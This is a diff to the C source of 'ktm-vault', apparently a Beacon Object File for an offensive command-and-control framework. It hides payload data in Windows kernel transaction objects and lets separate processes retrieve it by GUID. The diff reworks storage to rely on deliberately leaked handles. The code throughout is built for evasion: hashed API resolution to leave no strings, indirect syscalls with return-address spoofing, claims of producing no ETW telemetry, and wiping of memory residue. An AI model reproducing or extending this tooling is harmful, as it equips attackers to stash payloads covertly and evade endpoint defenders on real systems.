@@ -1,41 +1,48 @@
 /*
- * ktm-vault -- volatile KTM kernel objects as zero-IO covert data store
+ * ktm-vault -- KTM kernel objects as zero-IO covert data store
  *              with cross-process UOW GUID rendezvous.
  *
- * Novel primitive chain (5 under-documented behaviors):
+ * Novel primitive chain:
  *
- *   1. NtCreateTransactionManager with TRANSACTION_MANAGER_VOLATILE
- *      (CreateOptions=1) and NULL LogFileName creates an in-memory-only
- *      TM object in kernel pool.  No CLFS log file is created, no file
- *      I/O artifacts exist on disk.
+ *   1. NtCreateTransaction with a caller-chosen UOW GUID and
+ *      TmHandle=NULL creates a transaction under the system default
+ *      Transaction Manager.  The GUID at KTRANSACTION+0xb0 acts as
+ *      the rendezvous key.
  *
- *   2. NtCreateResourceManager under the volatile TM with a Description
- *      UNICODE_STRING stores additional data in the KRESOURCEMANAGER
- *      kernel object.
- *
- *   3. NtCreateTransaction with a caller-chosen UOW GUID stores the GUID
- *      at KTRANSACTION+0xb0.  This GUID acts as the rendezvous key.
- *
- *   4. NtSetInformationTransaction(TransactionPropertiesInformation,
+ *   2. NtSetInformationTransaction(TransactionPropertiesInformation,
  *      class=1) writes payload into the Description field stored in
  *      kernel pool via TmpSetTransactionProperties.  For capacity
  *      scaling, create N transactions each carrying up to 128 bytes,
  *      with UOW GUIDs acting as chunk indices.
  *
- *   5. Cross-process retrieval: NtOpenTransaction with TmHandle=NULL
+ *   3. Transaction handles are intentionally kept open in the host
+ *      process (handle-leak persistence).  The kernel objects remain
+ *      alive as long as the host process holds the handles.
+ *
+ *   4. Cross-process retrieval: NtOpenTransaction with TmHandle=NULL
  *      searches ALL transaction managers globally by UOW GUID.  Two
  *      unrelated processes rendezvous via a 16-byte GUID without handle
  *      inheritance, named objects, or any traditional IPC.  The receiver
  *      calls NtQueryInformationTransaction(TransactionPropertiesInformation)
- *      to extract the Description.  NtRollbackTransaction + NtClose frees
- *      all kernel objects.  Zero ETW-TI events generated for any step.
+ *      to extract the Description.
+ *
+ *   5. Cleanup: NtOpenTransaction by GUID, NtRollbackTransaction +
+ *      NtClose frees all kernel objects and associated pool.  Zero
+ *      ETW-TI events generated for any step.
  *
  * All module/export resolution via PEB walk + DJB2 hash (zero string
  * residue).  NT syscalls dispatched via Hell's Hall + indirect gadget +
  * return-address spoofing.
  *
+ * Persistence model: transaction handles leak into the host process.
+ * Data is accessible (store/retrieve) while the host process is alive.
+ * The operator MUST run cleanup (mode 3) before the host process exits.
+ * This design is compatible with Windows 10 1607+ and all Windows 11
+ * builds including Insider Preview 29728+, which restricted volatile TM
+ * transaction creation.
+ *
  * Modes:
- *   1 (store)    - create volatile TM/RM/Transaction(s), store payload
+ *   1 (store)    - create transactions, store payload (handles leak)
  *   2 (retrieve) - open transaction(s) by UOW GUID, read Description
  *   3 (cleanup)  - rollback and close all KTM objects
  *
@@ -81,8 +88,6 @@ typedef LONG NTSTATUS;
  * ====================================================================== */
 
 /* ntdll.dll KTM syscall stubs */
-#define H_NtCreateTransactionManager        0x4cdcbbbcu
-#define H_NtCreateResourceManager           0x41f0c33eu
 #define H_NtCreateTransaction               0xb0ecc001u
 #define H_NtSetInformationTransaction       0xf4ab09dfu
 #define H_NtQueryInformationTransaction     0x898b8289u
@@ -133,37 +138,28 @@ typedef TRANSACTION_PROPERTIES_INFORMATION KV_TXN_PROPS;
 /* OBJ_CASE_INSENSITIVE */
 #define KV_OBJ_CASE_INSENSITIVE          0x00000040u
 
-/* Per-chunk capacity: Description field.
- * NtCreateTransaction caps at 0x80 bytes (64 WCHARs).
- * NtSetInformationTransaction goes through TmpSetTransactionProperties
- * which may allow more.  We use 128 bytes (64 WCHARs) as the safe
- * per-chunk payload -- half the kernel buffer.  Empirically verified. */
-#define KV_CHUNK_BYTES  128u
+/* Explicit byte offset to the Description field in
+ * TRANSACTION_PROPERTIES_INFORMATION: IsolationLevel(4) +
+ * IsolationFlags(4) + Timeout(8) + Outcome(4) +
+ * DescriptionLength(4) = 24 bytes.
+ * Using a constant instead of sizeof avoids MinGW struct
+ * padding mismatches with the kernel's expected layout. */
+#define KV_TXN_PROPS_DESC_OFF  24u
 
-/* Max total payload: 128 chunks * 128 bytes = 16 KB */
-#define KV_MAX_CHUNKS   128u
+/* Per-chunk capacity: Description field.
+ * The kernel enforces a maximum of 64 WCHARs (128 bytes) for
+ * the Description in TRANSACTION_PROPERTIES_INFORMATION.
+ * Each payload byte is encoded as one WCHAR, so the maximum
+ * raw payload per chunk is 64 bytes. */
+#define KV_CHUNK_BYTES  64u
+
+/* Max total payload: 256 chunks * 64 bytes = 16 KB */
+#define KV_MAX_CHUNKS   256u
 #define KV_MAX_PAYLOAD  (KV_MAX_CHUNKS * KV_CHUNK_BYTES)
 
 /* ======================================================================
  * Function pointer typedefs for NT KTM APIs
  * ====================================================================== */
-
-typedef NTSTATUS (NTAPI *FN_NtCreateTransactionManager)(
-    PHANDLE TmHandle,
-    ACCESS_MASK DesiredAccess,
-    KV_OBJECT_ATTRIBUTES *ObjectAttributes,
-    KV_UNICODE_STRING *LogFileName,
-    ULONG CreateOptions,
-    ULONG CommitStrength);
-
-typedef NTSTATUS (NTAPI *FN_NtCreateResourceManager)(
-    PHANDLE ResourceManagerHandle,
-    ACCESS_MASK DesiredAccess,
-    HANDLE TmHandle,
-    GUID *RmGuid,
-    KV_OBJECT_ATTRIBUTES *ObjectAttributes,
-    ULONG CreateOptions,
-    KV_UNICODE_STRING *Description);
 
 typedef NTSTATUS (NTAPI *FN_NtCreateTransaction)(
     PHANDLE TransactionHandle,
@@ -210,8 +206,6 @@ typedef BOOLEAN (NTAPI  *FN_RtlFreeHeap)(HANDLE, ULONG, LPVOID);
  * Syscall entries
  * ====================================================================== */
 
-static SC_ENTRY sc_create_tm;
-static SC_ENTRY sc_create_rm;
 static SC_ENTRY sc_create_txn;
 static SC_ENTRY sc_set_info_txn;
 static SC_ENTRY sc_query_info_txn;
@@ -270,10 +264,6 @@ static void guid_set_index(GUID *g, const GUID *base, UINT32 idx)
 static int resolve_all(PVOID ntdll, PVOID kb)
 {
     /* NT syscalls via Hell's Hall */
-    if (!sc_resolve(ntdll, H_NtCreateTransactionManager, &sc_create_tm))
-        return 0;
-    if (!sc_resolve(ntdll, H_NtCreateResourceManager, &sc_create_rm))
-        return 0;
     if (!sc_resolve(ntdll, H_NtCreateTransaction, &sc_create_txn))
         return 0;
     if (!sc_resolve(ntdll, H_NtSetInformationTransaction, &sc_set_info_txn))
@@ -305,64 +295,31 @@ static int resolve_all(PVOID ntdll, PVOID kb)
 }
 
 /* ======================================================================
- * do_store -- create volatile TM/RM, store payload in Transaction
- *             Description fields across N chunks.
+ * do_store -- create transactions under the default TM, store payload
+ *             in Description fields across N chunks.
+ *
+ * Transaction handles are intentionally NOT closed.  They leak into
+ * the host process handle table, keeping the kernel objects alive.
+ * This is the persistence mechanism: data is accessible via
+ * NtOpenTransaction by GUID as long as the host process is running.
+ * The operator MUST run cleanup (mode 3) before the host exits.
  *
  * Returns 1 on success, 0 on failure.
- * On success, prints the number of chunks stored plus TM/RM handles
- * (operator uses these for cleanup if needed).
  * ====================================================================== */
 
 static int do_store(const GUID *baseGuid, const BYTE *payload, UINT32 payloadLen)
 {
     NTSTATUS st;
-    HANDLE   hTm   = NULL;
-    HANDLE   hRm   = NULL;
-    GUID     rmGuid;
     UINT32   nChunks, i;
     UINT32   offset;
+    UINT32   nOpened = 0;
+    HANDLE   openedTxn[KV_MAX_CHUNKS];
     KV_OBJECT_ATTRIBUTES oa;
 
     bof_zero((volatile BYTE *)&oa, sizeof(oa));
     oa.Length = sizeof(oa);
+    bof_zero((volatile BYTE *)openedTxn, sizeof(openedTxn));
 
-    /* 1. Create volatile Transaction Manager (no log file, no disk I/O) */
-    st = ISYSCALL6(&sc_create_tm,
-        &hTm,
-        (ULONG_PTR)(TRANSACTIONMANAGER_CREATE_RM |
-                     TRANSACTIONMANAGER_QUERY_INFORMATION),
-        &oa,
-        (ULONG_PTR)0,                       /* LogFileName = NULL */
-        (ULONG_PTR)TRANSACTION_MANAGER_VOLATILE,
-        (ULONG_PTR)0);                      /* CommitStrength */
-
-    if (!NT_SUCCESS(st) || !hTm) {
-        BeaconPrintf(CALLBACK_ERROR, EFMT("s1", "TM 0x%08x"), (unsigned)st);
-        return 0;
-    }
-
-    /* 2. Create Resource Manager under volatile TM.
-     * Use a fixed GUID derived from the base GUID for the RM. */
-    bof_cpy((volatile BYTE *)&rmGuid, (const BYTE *)baseGuid, sizeof(GUID));
-    rmGuid.Data1 ^= 0xDEADBEEF;
-
-    st = ISYSCALL7(&sc_create_rm,
-        &hRm,
-        (ULONG_PTR)RESOURCEMANAGER_ENLIST,
-        hTm,
-        &rmGuid,
-        &oa,
-        (ULONG_PTR)0,                       /* CreateOptions */
-        (ULONG_PTR)0);                      /* Description = NULL */
-
-    if (!NT_SUCCESS(st) || !hRm) {
-        BeaconPrintf(CALLBACK_ERROR, EFMT("s2", "RM 0x%08x"), (unsigned)st);
-        ISYSCALL1(&sc_close, hTm);
-        return 0;
-    }
-
-    /* 3. For each chunk: create a Transaction with an indexed UOW GUID,
-     *    then set the Description with the payload chunk. */
     nChunks = (payloadLen + KV_CHUNK_BYTES - 1) / KV_CHUNK_BYTES;
     if (nChunks == 0) nChunks = 1;
 
@@ -373,7 +330,7 @@ static int do_store(const GUID *baseGuid, const BYTE *payload, UINT32 payloadLen
         UINT32 chunkLen;
         UINT32 descWchars;
         UINT32 infoBufSize;
-        KV_TXN_PROPS *pInfo;
+        BYTE  *pInfo;
 
         guid_set_index(&chunkGuid, baseGuid, i);
 
@@ -381,8 +338,9 @@ static int do_store(const GUID *baseGuid, const BYTE *payload, UINT32 payloadLen
         if (chunkLen > KV_CHUNK_BYTES)
             chunkLen = KV_CHUNK_BYTES;
 
-        /* Create transaction with the chunk GUID.
+        /* Create transaction under the default TM (TmHandle=NULL).
          * Access: SET_INFORMATION for writing Description,
+         *         QUERY_INFORMATION for retrieval verification,
          *         ROLLBACK for cleanup. */
         st = ISYSCALL10(&sc_create_txn,
             &hTxn,
@@ -391,7 +349,7 @@ static int do_store(const GUID *baseGuid, const BYTE *payload, UINT32 payloadLen
                          TRANSACTION_ROLLBACK),
             &oa,
             &chunkGuid,
-            hTm,
+            (ULONG_PTR)0,                   /* TmHandle = NULL (default) */
             (ULONG_PTR)0,                   /* CreateOptions */
             (ULONG_PTR)0,                   /* IsolationLevel */
             (ULONG_PTR)0,                   /* IsolationFlags */
@@ -404,30 +362,32 @@ static int do_store(const GUID *baseGuid, const BYTE *payload, UINT32 payloadLen
             goto store_fail;
         }
 
-        /* Encode payload bytes into WCHARs: each payload byte stored as
-         * the low byte of a WCHAR.  This is the simplest encoding that
-         * preserves arbitrary binary data through the UNICODE_STRING
-         * Description field. */
-        descWchars = chunkLen;
-        infoBufSize = (UINT32)(
-            sizeof(KV_TXN_PROPS) +
-            (descWchars * sizeof(WCHAR)));
+        openedTxn[nOpened++] = hTxn;
 
-        pInfo = (KV_TXN_PROPS *)heap_alloc(infoBufSize);
+        /* Build TRANSACTION_PROPERTIES_INFORMATION buffer manually
+         * using the explicit field offset to avoid struct padding
+         * mismatches between MinGW and the kernel.  Each payload
+         * byte is stored as the low byte of a WCHAR. */
+        descWchars = chunkLen;
+        infoBufSize = KV_TXN_PROPS_DESC_OFF +
+                      (descWchars * sizeof(WCHAR));
+
+        pInfo = (BYTE *)heap_alloc(infoBufSize);
         if (!pInfo) {
             BeaconPrintf(CALLBACK_ERROR, EFMT("s4", "alloc"));
-            ISYSCALL1(&sc_close, hTxn);
             goto store_fail;
         }
         bof_zero((volatile BYTE *)pInfo, infoBufSize);
 
-        pInfo->DescriptionLength = descWchars * sizeof(WCHAR);
+        /* DescriptionLength at offset 20 */
+        *(ULONG *)(pInfo + 20) = descWchars * sizeof(WCHAR);
 
-        /* Encode: each byte -> one WCHAR (low byte) */
+        /* Encode: each byte -> one WCHAR at offset 24+ */
         {
             UINT32 j;
+            WCHAR *desc = (WCHAR *)(pInfo + KV_TXN_PROPS_DESC_OFF);
             for (j = 0; j < chunkLen; j++) {
-                pInfo->Description[j] = (WCHAR)payload[offset + j];
+                desc[j] = (WCHAR)payload[offset + j];
             }
         }
 
@@ -445,35 +405,30 @@ static int do_store(const GUID *baseGuid, const BYTE *payload, UINT32 payloadLen
         if (!NT_SUCCESS(st)) {
             BeaconPrintf(CALLBACK_ERROR,
                 EFMT("s5", "set %u 0x%08x"), i, (unsigned)st);
-            ISYSCALL1(&sc_close, hTxn);
             goto store_fail;
         }
 
-        /* Close transaction handle.  The kernel object persists because
-         * it is part of the volatile TM and has not been rolled back. */
-        ISYSCALL1(&sc_close, hTxn);
+        /* Handle intentionally NOT closed.  It leaks into the host
+         * process, keeping the transaction object alive in kernel
+         * pool.  NtOpenTransaction by GUID will find it from any
+         * process while the host process is running. */
         offset += chunkLen;
     }
-
-    /* Close RM handle (kernel object persists under volatile TM) */
-    ISYSCALL1(&sc_close, hRm);
-    hRm = NULL;
-
-    /* Close TM handle.  The KTM kernel objects remain alive as long as
-     * any transaction referencing the TM is not rolled back. */
-    ISYSCALL1(&sc_close, hTm);
-    hTm = NULL;
 
     BeaconPrintf(CALLBACK_OUTPUT, "stored %u bytes in %u chunks",
         payloadLen, nChunks);
     return 1;
 
 store_fail:
-    /* Rollback any existing transactions by closing the TM.
-     * When the volatile TM's last reference drops, all child objects
-     * (RM, transactions) are cleaned up by the kernel. */
-    if (hRm) ISYSCALL1(&sc_close, hRm);
-    if (hTm) ISYSCALL1(&sc_close, hTm);
+    /* On failure, rollback and close all transaction handles opened
+     * so far to avoid orphaned kernel objects. */
+    for (i = 0; i < nOpened; i++) {
+        if (openedTxn[i]) {
+            ISYSCALL2(&sc_rollback_txn, openedTxn[i],
+                (ULONG_PTR)1 /* Wait=TRUE */);
+            ISYSCALL1(&sc_close, openedTxn[i]);
+        }
+    }
     return 0;
 }
 
@@ -511,13 +466,13 @@ static int do_retrieve(const GUID *baseGuid)
     for (i = 0; i < KV_MAX_CHUNKS; i++) {
         HANDLE hTxn = NULL;
         GUID   chunkGuid;
-        BYTE   queryBuf[sizeof(KV_TXN_PROPS) +
+        BYTE   queryBuf[KV_TXN_PROPS_DESC_OFF +
                          (KV_CHUNK_BYTES * sizeof(WCHAR)) + 64];
-        KV_TXN_PROPS *pInfo;
         ULONG  retLen = 0;
         UINT32 descWchars;
         UINT32 chunkBytes;
         UINT32 j;
+        WCHAR *desc;
 
         guid_set_index(&chunkGuid, baseGuid, i);
 
@@ -538,12 +493,11 @@ static int do_retrieve(const GUID *baseGuid)
 
         /* Query Description */
         bof_zero((volatile BYTE *)queryBuf, sizeof(queryBuf));
-        pInfo = (KV_TXN_PROPS *)queryBuf;
 
         st = ISYSCALL5(&sc_query_info_txn,
             hTxn,
             (ULONG_PTR)KV_TXN_PROPS_CLASS,
-            pInfo,
+            queryBuf,
             (ULONG_PTR)sizeof(queryBuf),
             &retLen);
 
@@ -555,10 +509,12 @@ static int do_retrieve(const GUID *baseGuid)
             break;
         }
 
-        /* Decode: each WCHAR -> one byte (low byte) */
-        descWchars = pInfo->DescriptionLength / sizeof(WCHAR);
+        /* Decode: read DescriptionLength at offset 20, then each
+         * WCHAR at offset 24+ -> one byte (low byte) */
+        descWchars = *(ULONG *)(queryBuf + 20) / sizeof(WCHAR);
         chunkBytes = descWchars;
         if (chunkBytes > KV_CHUNK_BYTES) chunkBytes = KV_CHUNK_BYTES;
+        desc = (WCHAR *)(queryBuf + KV_TXN_PROPS_DESC_OFF);
 
         if (outSize + chunkBytes > outCap) {
             /* Exceeded buffer, truncate */
@@ -566,7 +522,7 @@ static int do_retrieve(const GUID *baseGuid)
         }
 
         for (j = 0; j < chunkBytes; j++) {
-            outBuf[outSize + j] = (BYTE)(pInfo->Description[j] & 0xFF);
+            outBuf[outSize + j] = (BYTE)(desc[j] & 0xFF);
         }
         outSize += chunkBytes;
 
@@ -722,8 +678,6 @@ void go(char *args, int len)
     }
 
     /* Zero syscall entries to prevent memory residue. */
-    bof_zero((volatile BYTE *)&sc_create_tm,      sizeof(SC_ENTRY));
-    bof_zero((volatile BYTE *)&sc_create_rm,       sizeof(SC_ENTRY));
     bof_zero((volatile BYTE *)&sc_create_txn,      sizeof(SC_ENTRY));
     bof_zero((volatile BYTE *)&sc_set_info_txn,    sizeof(SC_ENTRY));
     bof_zero((volatile BYTE *)&sc_query_info_txn,  sizeof(SC_ENTRY));
